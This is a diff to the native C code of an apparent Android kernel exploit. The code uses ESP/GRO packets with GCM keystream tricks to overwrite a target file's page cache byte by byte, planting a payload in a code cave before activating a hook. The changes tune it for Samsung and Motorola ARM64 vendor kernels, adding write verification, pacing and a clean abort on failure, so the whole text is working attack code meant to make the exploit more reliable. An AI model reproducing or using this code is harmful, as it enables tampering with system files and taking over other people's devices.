@@ -2115,11 +2115,15 @@ static int gro_write_byte(int fd, int sock, int off, unsigned char desired,
                        off, e, strerror(e));
         return -e;
     }
+    /* A GCM write always scrambles the following bytes in the referenced
+     * fragment.  Never send a packet when the first byte already matches:
+     * doing so would damage bytes that the sequential writer has not reached
+     * yet. */
+    if (cur == desired) return 0;
 #if defined(__arm__) && !defined(__aarch64__)
     /* Older 32-bit kernels can complete the UDP receive asynchronously.  Do
      * not advance the relay until the page-cache byte is observable; this
      * also turns a non-vulnerable kernel into a bounded, clean abort. */
-    if (cur == desired) return 0;
 #endif
     unsigned char ks = (unsigned char)(cur ^ desired);
     uint16_t nonce = GRO_IV_TAB[ks];
@@ -2186,6 +2190,30 @@ static int gro_write_byte(int fd, int sock, int off, unsigned char desired,
                        off, e, strerror(e));
     }
     return -EIO;
+#else
+    /* On newer ARM64 vendor kernels send()/splice() only means that the
+     * packet entered the socket queue.  Advancing immediately can let later
+     * byte writes overtake the page-cache update, especially when the target
+     * page is shared by init.  Serialize non-no-op writes on the observed
+     * page-cache byte; no-op writes still need a short pacing delay because
+     * their trailing bytes are part of the GRO side effect. */
+    if (cur != desired) {
+        for (int attempt = 0; attempt < 12; attempt++) {
+            usleep(5000);
+            unsigned char check = 0;
+            if (pread(fd, &check, 1, off) == 1 && check == desired)
+                return 0;
+        }
+        unsigned char check = 0;
+        if (pread(fd, &check, 1, off) == 1)
+            log_append("gro: verify off=0x%x observed=%02x expected=%02x\n",
+                       off, check, desired);
+        else
+            log_append("gro: verify off=0x%x read failed errno=%d (%s)\n",
+                       off, errno, strerror(errno));
+        return -EIO;
+    }
+    usleep(5000);
 #endif
     return 0;
 }
@@ -2966,6 +2994,12 @@ nativeGroRelayArm64(
     }
     g_gro_spi = (uint32_t)spiValue;
     g_gro_sender_port = (int)senderPort;
+    /* Samsung's 6.1 branch can queue several ESP/GRO writes before the
+     * page-cache store becomes visible.  The per-byte completion check in
+     * gro_write_byte keeps this bounded and avoids the old 900-second style
+     * blind wait. */
+    g_gro_delay_us = 5000;
+    g_gro_diag_writes = 0;
     uint32_t seq = (uint32_t)seqStart;
 
     jsize core_len = (*env)->GetArrayLength(env, jCore);
@@ -3211,8 +3245,16 @@ nativeGroRelayArm64(
     int fails = 0;
     for (int i = 0; i < final_size; i++) {
         int r = gro_write_byte(fd, sock, (int)cave_off + i, payload[i], ++seq);
-        if (r < 0) { fails++; if (fails > 8) break; }
+        if (r < 0) { fails++; break; }
         usleep(g_gro_delay_us);
+    }
+    if (fails) {
+        log_append("gro: page-cache write failed before body completion; refusing hook activation\n");
+        close(sock);
+        close(fd);
+        free(payload);
+        free(core);
+        return (*env)->NewStringUTF(env, g_log);
     }
     /* Moto's GRO/page-cache path leaves the remainder of the supplied page
      * dirty after a short tail write.  Fill the rest of the saved cave page
@@ -3224,10 +3266,18 @@ nativeGroRelayArm64(
         for (int i = final_size; i < g_gro_saved_len; i++) {
             int r = gro_write_byte(fd, sock, (int)cave_off + i,
                                    g_gro_saved[i], ++seq);
-            if (r < 0) { fails++; if (fails > 8) break; }
+            if (r < 0) { fails++; break; }
             page_fill++;
             usleep(g_gro_delay_us);
         }
+    }
+    if (fails) {
+        log_append("gro: cave-page repair failed; refusing hook activation\n");
+        close(sock);
+        close(fd);
+        free(payload);
+        free(core);
+        return (*env)->NewStringUTF(env, g_log);
     }
     log_append("gro: body written (%d bytes) + page fill (%d bytes, %d failures)\n",
                final_size, page_fill, fails);
